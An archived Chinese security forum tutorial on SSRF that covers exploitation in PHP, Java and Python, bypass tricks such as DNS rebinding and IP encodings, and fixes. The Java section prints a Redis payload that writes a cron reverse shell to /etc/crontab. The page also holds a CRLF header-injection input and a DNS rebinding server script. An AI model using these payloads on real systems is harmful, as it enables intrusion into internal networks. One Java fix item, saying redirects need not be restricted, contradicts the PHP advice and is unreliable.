@@ -1,0 +1,422 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>SSRF漏洞(原理&amp;绕过姿势)</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>SSRF漏洞(原理&amp;绕过姿势)</h1>
+
+<div class="meta">
+
+作者：ihope
+
+<br>
+
+发布时间：2017-07-15 03:54:08
+
+<br>
+
+浏览：82863
+
+&nbsp;&nbsp;
+
+评论：44
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">SSRF漏洞(原理&amp;绕过姿势)</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-07-15 03:54:08</span>
+<span class="meta_comments"><a href="articles-41070.html#comments">44</a></span>
+                        <span class="meta_author"><a href="members-profile-7217.html" title="ihope" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ihope</a></span>
+                        <span class="meta_eyes">82863</span>
+                        <span class="meta_thumbs_up">6</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+[+] Author: Hope<br>
+[+] Team: 希望Team<br>
+<br>
+<strong><font size="4">0x00 前言</font></strong><br>
+<font size="4"></font>文章不足之处，望多指正。<br>
+<font size="4"><strong><br>
+0x01 概述</strong></font><br>
+<font size="4"></font>SSRF（Server-Side Request Forgery, 服务端请求伪造）利用漏洞可以发起网络请求来攻击内网服务。<br>
+利用SSRF能实现以下效果:<br>
+1）&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;扫描内网（主机信息收集，Web应用指纹识别）<br>
+2）&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;根据所识别应用发送构造的Payload进行攻击<br>
+3）&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Denial of service<br>
+<br>
+<strong><font size="4">0x02 漏洞利用 </font></strong><strong><font size="3"><br>
+</font></strong><br>
+<font size="4"></font><strong><font size="3">a)&nbsp; &nbsp;&nbsp; &nbsp;SSRF in PHP</font></strong><br>
+<font size="3"></font><br>
+<strong>1.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;环境搭建</strong><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170715043436b569878de85cb8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170715043436b569878de85cb8.png" class="size-full visible animated" width="480px"></a></div><br>
+<div id="code2"><pre><code>&lt;?PHP<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$URL = $_GET['URL'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$CH = CURL_INIT();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CURL_SETOPT($CH, CURLOPT_URL, $URL);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CURL_SETOPT($CH, CURLOPT_HEADER, FALSE);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CURL_SETOPT($CH, CURLOPT_RETURNTRANSFER, TRUE);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CURL_SETOPT($CH, CURLOPT_SSL_VERIFYPEER, FALSE);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// 允许302跳转<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CURL_SETOPT($CH, CURLOPT_FOLLOWLOCATION, TRUE);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$RES = CURL_EXEC($CH);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;// 设置CONTENT-TYPE<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;HEADER('CONTENT-TYPE: IMAGE/PNG');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CURL_CLOSE($CH) ;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;//返回响应<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ECHO $RES;<br>
+?&gt;</code></pre></div><br>
+
+<br>
+方便大家更直观了解，上述代码用来模拟ssrf，使用curl发起网络请求然后返回客户端，这里我请求加载图片<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707150219940a629af3df0afe.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707150219940a629af3df0afe.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>2.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;利用方式</strong><br>
+<br>
+一般发起网络请求中会使用libcurl库，来看下它所支持的协议<br>
+<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170715022214ee392604f7bf20.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170715022214ee392604f7bf20.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+除了http/https，还有一些可利用的协议如下<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;DICT<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17071502341f59ae08996ee0a4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17071502341f59ae08996ee0a4.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+除了泄露安装软件版本信息，还可以查看端口，操作内网redis服务等<br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;File<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707150231fb011955f6bc8620.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707150231fb011955f6bc8620.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Gopher<br>
+万能协议（利用Gopher攻击Redis、攻击Fastcgi 等<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;FTP(S)/SMB(S)<br>
+匿名访问及爆破<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Tftp<br>
+UDP协议&nbsp;&nbsp;发送UDP数据包<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Telnet<br>
+SSH/Telnet匿名访问及爆破<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17071504183645028ad442529b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17071504183645028ad442529b.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17071504198770c3d75050df8a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17071504198770c3d75050df8a.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong>3.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;总结</strong><br>
+<div id="code3"><pre><code>file_get_contents()<br>
+fsockopen()<br>
+curl_exec()</code></pre></div><br>
+以上三个函数使用不当会造成SSRF漏洞<br>
+<br>
+<div id="code4"><pre><code>大部分 PHP 并不会开启 fopen 的 gopher wrapper<br>
+file_get_contents 的 gopher 协议不能 URLencode<br>
+file_get_contents 关于 Gopher 的 302 跳转有 bug，导致利用失败<br>
+curl/libcurl 7.43 上 gopher 协议存在 bug（%00 截断），经测试 7.49 可用<br>
+curl_exec() //默认不跟踪跳转，<br>
+file_get_contents() // file_get_contents支持php://input协议</code></pre></div><br>
+
+<br>
+修复方案：<br>
+•&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;限制协议为HTTP、HTTPS<br>
+•&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;禁止30x跳转<br>
+•&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;设置URL白名单或者限制内网IP<br>
+<br>
+需要注意的是，回显是能否成功利用的重要的条件，在某些场景协议限定为HTTP模式且没有回显，利用<br>
+会相对复杂了。<br>
+<br>
+<font size="3"><strong>b)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SSRF in Java</strong></font><br>
+<font size="3"></font><strong>1.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;环境搭建</strong><br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17071503526f0985e9d3c3e80e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17071503526f0985e9d3c3e80e.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+编写脚本扫描内网开放端口的主机<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707150356deb4bf18acc74536.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707150356deb4bf18acc74536.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+通过ssrf 探测到内网中redis服务器 ‘172.19.0.2:6379’正常访问<br>
+<br>
+构造脚本写入 目录‘/etc/crontab‘<br>
+<div id="code5"><pre><code>```<br>
+set 1 "\n\n\n\n* * * * * root bash -i &gt;&amp; /dev/tcp/172.18.0.1/21 0&gt;&amp;1\n\n\n\n"<br>
+config set dir /etc/<br>
+config set dbfilename crontab<br>
+save<br>
+```</code></pre></div><br>
+进行url编码：<br>
+<div id="code6"><pre><code>```<br>
+test%0D%0A%0D%0Aset%201%20%22%5Cn%5Cn%5Cn%5Cn*%20*%20*%20*%20*%20root%20bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2F172.18.0.1%2F21%200%3E%261%5Cn%5Cn%5Cn%5Cn%22%0D%0Aconfig%20set%20dir%20%2Fetc%2F%0D%0Aconfig%20set%20dbfilename%20crontab%0D%0Asave%0D%0A%0D%0Aaaa<br>
+```</code></pre></div><br>
+反弹shell<br>
+ <br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170715035791ef93a09086df62.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170715035791ef93a09086df62.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<strong><font size="2">2.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;利用方式</font></strong><br>
+网络请求支持的协议如下<br>
+http，https，file，ftp，mailto，jar，netdoc<br>
+对比php的ssrf，java这块利用相对局限，<br>
+<font size="2"><br>
+<strong>3.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;总结</strong></font><br>
+以下几种类引用不当会造成SSRF<br>
+Request类，URL类的openStream，HttpClient类，URLConnection和HttpURLConnection类，<br>
+修复方案：<br>
+•&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;限制协议为HTTP、HTTPS<br>
+•&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;不用限制302重定向<br>
+•&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;设置URL白名单或者限制内网IP<br>
+<br>
+<font size="3"><strong>c)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;SSRF in Python</strong></font><br>
+<font size="3"></font><strong>1.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;环境搭建</strong><br>
+HTTP Header Injection in Python urllib&nbsp;&nbsp;，<br>
+当使用了Python 的urllib库，请求url为用户可控时，就可能存在ssrf漏洞，且可以通过漏洞python urllib http头注入实现对内网未授权仿问的redis 服务器getshell<br>
+Python 测试脚本代码:test.py<div id="code0"><pre><code class="py">#!/usr/bin/env python3<br>
+<br>
+import sys<br>
+import urllib<br>
+import urllib.error<br>
+import urllib.request<br>
+<br>
+url = sys.argv[1]<br>
+<br>
+try:<br>
+&nbsp; &nbsp; info = urllib.request.urlopen(url).info()<br>
+&nbsp; &nbsp; print(info)<br>
+except urllib.error.URLError as e:<br>
+&nbsp; &nbsp; print(e)</code></pre></div>测试一下通过http头注入来向redis写入普通的文本： <br>
+<br>
+<div id="code7"><pre><code>./test.py http://127.0.0.1%0d%0aX-injected:%20header%0d%0ax-leftover:%20:12345/foo</code></pre></div><br>
+
+<br>
+
+<div id="code8"><pre><code>GET /foo HTTP/1.1<br>
+Accept-Encoding: identity<br>
+User-Agent: Python-urllib/3.4<br>
+Host: 127.0.0.1<br>
+X-injected: header<br>
+x-leftover: :12345<br>
+Connection: close</code></pre></div><br>
+<strong>2.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;漏洞利用</strong><br>
+通过Redis的通讯协议来突破空格的限制：(具体利用参考链接下方<br>
+<strong>3.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;总结</strong><br>
+修复方案：<br>
+1.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;解析目标URL，获取其Host<br>
+2.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;解析Host，获取Host指向的IP地址<br>
+3.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;检查IP地址是否为内网IP<br>
+4.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;请求URL<br>
+5.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;如果有跳转，拿出跳转URL，执行1<br>
+<br>
+<font size="4"><strong>0x03 挖掘漏洞</strong></font><br>
+<font size="4"></font>对外发起网络请求的地方都可能存在SSRF漏洞，列举<br>
+图片加载下载，分享页面，在线翻译，未公开的api（从远程服务器请求资源 <br>
+文件处理，编码处理, 属性信息处理，<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;Ffpmg<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;ImageMaic<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+数据库内置功能<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;PostgreSQL<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;MongoDB<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;CouchDB<br>
+<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/1707150408d39c5b2dcf5e1a20.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/1707150408d39c5b2dcf5e1a20.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<strong><font size="4">0x04 绕过技巧</font></strong><br>
+<font size="4"></font>@<br>
+添加端口号<br>
+短网址绕过<br>
+指向任意IP的域名xip.io<br>
+10.0.0.1.xip.io&nbsp; &nbsp;resolves to&nbsp; &nbsp;10.0.0.1<br>
+<a href="https://www.t00ls.com/" target="_blank">www.10.0.0.1.xip.io</a>&nbsp; &nbsp;resolves to&nbsp; &nbsp;10.0.0.1<br>
+mysite.10.0.0.1.xip.io&nbsp; &nbsp;resolves to&nbsp; &nbsp;10.0.0.1<br>
+foo.bar.10.0.0.1.xip.io&nbsp; &nbsp;resolves to&nbsp; &nbsp;10.0.0.1<br>
+IP限制绕过<br>
+十进制转换 八进制转换 十六进制转换&nbsp;&nbsp;不同进制组合转换<br>
+协议限制绕过<br>
+栗子<br>
+当url协议限定只为http(s)时，可以利用follow redirect 特性<br>
+构造302跳转服务，<br>
+结合dict:// file:// gopher://<br>
+<br>
+<strong>DNS rebinding</strong><br>
+DNS重绑定可以利用于ssrf绕过 ，bypass 同源策略等，，，这里介绍三种方法<br>
+1.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;特定域名实现TTL=0<br>
+2.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;域名绑定两条A记录<br>
+<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/17071504123d70e2cc18f8f47a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/17071504123d70e2cc18f8f47a.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+1/4的概率，当第一次解析为外网ip，第二次解析为内网ip，就会成功。<br>
+3.&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;自建DNS服务器<br>
+步骤如下：添加一条ns记录和一条a记录<br>
+<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1707/170715041246bd966b70c219ba.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1707/170715041246bd966b70c219ba.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+Ns记录表示这个子域名test.h0pe.site指定由ns.h0pe.site域名服务器解析，<br>
+A记录表示ns.h0pe.site位置在ip地址xxx.xxx.xxx.xxx上<br>
+在这个ip地址上搭建DNS服务器，采用python库中的twisted库中的name模块，核心代码如下:<div id="code1"><pre><code class="py">from twisted.internet import reactor, defer<br>
+from twisted.names import client, dns, error, server<br>
+<br>
+record={}<br>
+<br>
+class DynamicResolver(object):<br>
+<br>
+&nbsp; &nbsp; def _doDynamicResponse(self, query):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;name = query.name.name<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if name not in record or record[name]&lt;1:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ip="104.160.43.154"<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;else:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ip="171.18.0.2"<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;if name not in record:<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;record[name]=0<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;record[name]+=1<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;print name+" ===&gt; "+ip<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;answer = dns.RRHeader(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;name=name,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;type=dns.A,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;cls=dns.IN,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;ttl=0,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;payload=dns.Record_A(address=b'%s'%ip,ttl=0)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;answers = [answer]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;authority = []<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;additional = []<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return answers, authority, additional<br>
+<br>
+&nbsp; &nbsp; def query(self, query, timeout=None):<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;return defer.succeed(self._doDynamicResponse(query))<br>
+<br>
+def main():<br>
+&nbsp; &nbsp; factory = server.DNSServerFactory(<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;clients=[DynamicResolver(), client.Resolver(resolv='/etc/resolv.conf')]<br>
+&nbsp; &nbsp; )<br>
+<br>
+&nbsp; &nbsp; protocol = dns.DNSDatagramProtocol(controller=factory)<br>
+&nbsp; &nbsp; reactor.listenUDP(53, protocol)<br>
+&nbsp; &nbsp; reactor.run()<br>
+<br>
+<br>
+<br>
+if __name__ == '__main__':<br>
+&nbsp; &nbsp; raise SystemExit(main())</code></pre></div>Root 权限运行，<br>
+<font size="4"><strong><br>
+0x05参考</strong></font><br>
+<font size="4"></font><a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fblog.safebuff.com%2F2016%2F07%2F03%2FSSRF-Tips%2F" target="_blank">http://blog.safebuff.com/2016/07/03/SSRF-Tips/</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwavr.feei.cn%2FSSRF%2F" target="_blank">http://wavr.feei.cn/SSRF/</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.leavesongs.com%2FPYTHON%2Fdefend-ssrf-vulnerable-in-python.html" target="_blank">https://www.leavesongs.com/PYTHON/defend-ssrf-vulnerable-in-python.html</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fbendawang.site%2Farticle%2F%25E5%2585%25B3%25E4%25BA%258EDNS-rebinding%25E7%259A%2584%25E6%2580%25BB%25E7%25BB%2593" target="_blank">http://bendawang.site/article/%E5%85%B3%E4%BA%8EDNS-rebinding%E7%9A%84%E6%80%BB%E7%BB%93</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fricterz.me%2Fposts%2F%25E5%2588%25A9%25E7%2594%25A8%2520gopher%2520%25E5%258D%258F%25E8%25AE%25AE%25E6%258B%2593%25E5%25B1%2595%25E6%2594%25BB%25E5%2587%25BB%25E9%259D%25A2" target="_blank">https://ricterz.me/posts/%E5%88%A9%E7%94%A8%20gopher%20%E5%8D%8F%E8%AE%AE%E6%8B%93%E5%B1%95%E6%94%BB%E5%87%BB%E9%9D%A2</a><br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fsecurity.tencent.com%2Findex.php%2Fblog%2Fmsg%2F106" target="_blank">https://security.tencent.com/index.php/blog/msg/106</a><br>
+<br>
+TCV=1<br>
+<br>
+<br>
+<font color="#ff0000">PS</font>:有没有在郑州工作的表哥，公司里招不招暑期实习生？有的话可以pm下，感谢</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/72/17_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-7217.html"><span>ihope</span></a><span class="posts">16篇文章</span><span class="posts">420篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">菜????</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
